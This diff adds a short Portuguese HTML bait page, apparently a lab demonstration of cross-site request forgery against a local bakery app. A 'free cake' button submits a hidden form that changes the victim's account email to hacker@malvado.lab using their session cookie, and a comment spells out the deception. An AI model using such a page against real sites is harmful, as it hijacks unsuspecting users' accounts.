@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html lang="pt-BR"><head><meta charset="utf-8"><title>Ganhe um bolo grátis!</title></head>
+<body style="font-family: sans-serif; text-align: center; padding-top: 60px">
+  <h1>🎂 Parabéns! Você ganhou um bolo!</h1>
+  <p>Clique no botão para resgatar.</p>
+
+  <!-- A vítima só vê o botão. O formulário aponta para a padaria
+       e o navegador manda junto o cookie de sessão dela. -->
+  <form action="http://127.0.0.1:3000/perfil/email" method="POST">
+    <input type="hidden" name="email" value="hacker@malvado.lab">
+    <button style="font-size: 20px; padding: 12px 24px">Resgatar bolo</button>
+  </form>
+</body></html>
